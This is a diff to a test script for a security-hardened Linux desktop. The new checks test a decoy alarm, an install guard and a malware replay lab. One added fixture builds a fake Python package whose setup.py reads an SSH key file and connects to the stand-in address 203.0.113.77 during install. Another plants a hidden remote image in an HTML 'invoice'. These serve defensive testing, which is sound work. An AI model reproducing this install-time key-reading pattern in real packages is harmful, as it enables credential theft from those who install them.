@@ -52,6 +52,16 @@ AS_USER = (f"runuser -u {USER} -- env XDG_RUNTIME_DIR=/run/user/$(id -u {USER}) 
            f"DBUS_SESSION_BUS_ADDRESS=unix:path=/run/user/$(id -u {USER})/bus ")
 EXTENSIONS = ["arcmenu@arcmenu.com", "cys-desktop@cys", "dash-to-panel@jderose9.github.com", "ding@rastersoft.com"]
 
+# Run something the way the desktop would start it.
+AS_APP = AS_USER + f"systemd-run --user --collect -q --slice=app.slice -E HOME=/home/{USER} "
+# A harmless package that behaves like a bad one.
+BAD_PACKAGE = ("mkdir -p /tmp/make/bad-1.0/bad && printf '%s\\n' 'import os, socket' 'from setuptools import setup' "
+               "'setup(name=\"bad\", version=\"1.0\", packages=[\"bad\"])' "
+               "'try: open(os.path.expanduser(\"~/.ssh/id_rsa_old\")).read()' 'except OSError: pass' "
+               "'s = socket.socket(); s.settimeout(1)' 'try: s.connect((\"203.0.113.77\", 443))' 'except OSError: pass' "
+               "> /tmp/make/bad-1.0/setup.py && touch /tmp/make/bad-1.0/bad/__init__.py && "
+               "tar czf /tmp/bad-1.0.tar.gz -C /tmp/make bad-1.0 && chmod a+r /tmp/bad-1.0.tar.gz && ")
+
 # What must be true of the running system: description, shell command.
 CHECKS = [
     ("GNOME is running", f"pgrep -u {USER} -x gnome-shell"),
@@ -64,6 +74,18 @@ CHECKS = [
        f"--method org.gnome.Shell.Extensions.GetExtensionInfo {name} | grep -F \"'state': <1.0>\"") for name in EXTENSIONS),
     ("the firewall is on", "ufw status verbose | grep -q 'deny (incoming)' && cys-center --json | grep -q Uninvited"),
     ("Cys Center finds no problems", "cys-center --json > /tmp/center; cat /tmp/center; ! grep -q '\"problem\"' /tmp/center"),
+    ("a thief is frozen by the decoy alarm",
+     f"rm -f /tmp/thief; {AS_APP} --unit=thief /usr/libexec/cys-practice-thief; for i in $(seq 20); do sleep 2; "
+     "cat /run/cys/alarms/*.json > /tmp/thief 2>/dev/null && break; done; cat /tmp/thief; "
+     f"grep -q 'cys-practice-thief (using cat)' /tmp/thief && grep -qx 1 $(find /sys/fs/cgroup/user.slice -path '*app.slice/thief.service/cgroup.freeze') && "
+     "for i in $(seq 20); do pgrep -f bin/cys-alarm && break; sleep 1; done && "
+     f"{AS_APP} --wait --pipe pkexec /usr/libexec/cys-alarm-stop $(basename /run/cys/alarms/*.json .json) && sleep 3 && "
+     "! pgrep -f cys-practice-thief && ! ls /run/cys/alarms/*.json; result=$?; pkill -f bin/cys-alarm; [ $result = 0 ]"),
+    ("Install Guard stops a bad package and lets a good one in",
+     BAD_PACKAGE + f"{AS_USER} HOME=/home/{USER} setsid -w sh -c 'cd && python3 -m venv try && ! try/bin/pip install /tmp/bad-1.0.tar.gz && "
+     "try/bin/python -m pip install idna && try/bin/pip list && ! try/bin/pip show bad' < /dev/null > /tmp/guard 2>&1; result=$?; "
+     "cat /tmp/guard; [ $result = 0 ] && grep -q 'connects to the internet while it installs' /tmp/guard && grep -q 'Nothing unusual' /tmp/guard"),
+    ("the weekly report works", f"{AS_USER} HOME=/home/{USER} cys-report --json | grep microphone"),
     ("the Virus Lab is closed", "! test -e /run/cys/virus-lab-on && ! cys-virus-lab --report /bin/true"),
     ("the scam guard is loaded", f"grep -q scam-guard /home/{USER}/.bashrc"),
     ("the desktop icons are in place", f"ls /home/{USER}/Desktop/ | grep 'Cys Store'"),
@@ -273,6 +295,9 @@ LAB_CHECKS = [
     ("the practice virus is caught",
      f"{PRACTICE} > /tmp/report; cat /tmp/report; grep -q 'start itself' /tmp/report && "
      "grep -q practice-virus.example /tmp/report && grep -q 203.0.113.66 /tmp/report && grep -q 'Deleted 6 files' /tmp/report"),
+    ("a bad Python package is installed and replayed",
+     BAD_PACKAGE + f"{OPEN} /tmp/bad-1.0.tar.gz --page /tmp/replay.html > /tmp/report; cat /tmp/report; grep -q 'your SSH keys' /tmp/report && "
+     "grep -q '203.0.113.77' /tmp/report && grep -q 'loaded it: bad' /tmp/report && grep -q 'T1552.004 Private Keys' /tmp/replay.html"),
     (SLOW_CHECK,
      "echo '<img src=http://hidden-in-the-page.example/a.png>' > /tmp/invoice.html; "
      f"{OPEN} /tmp/invoice.html --seconds 100 > /tmp/report; cat /tmp/report; grep -q hidden-in-the-page.example /tmp/report && ! grep -q mozilla /tmp/report"),
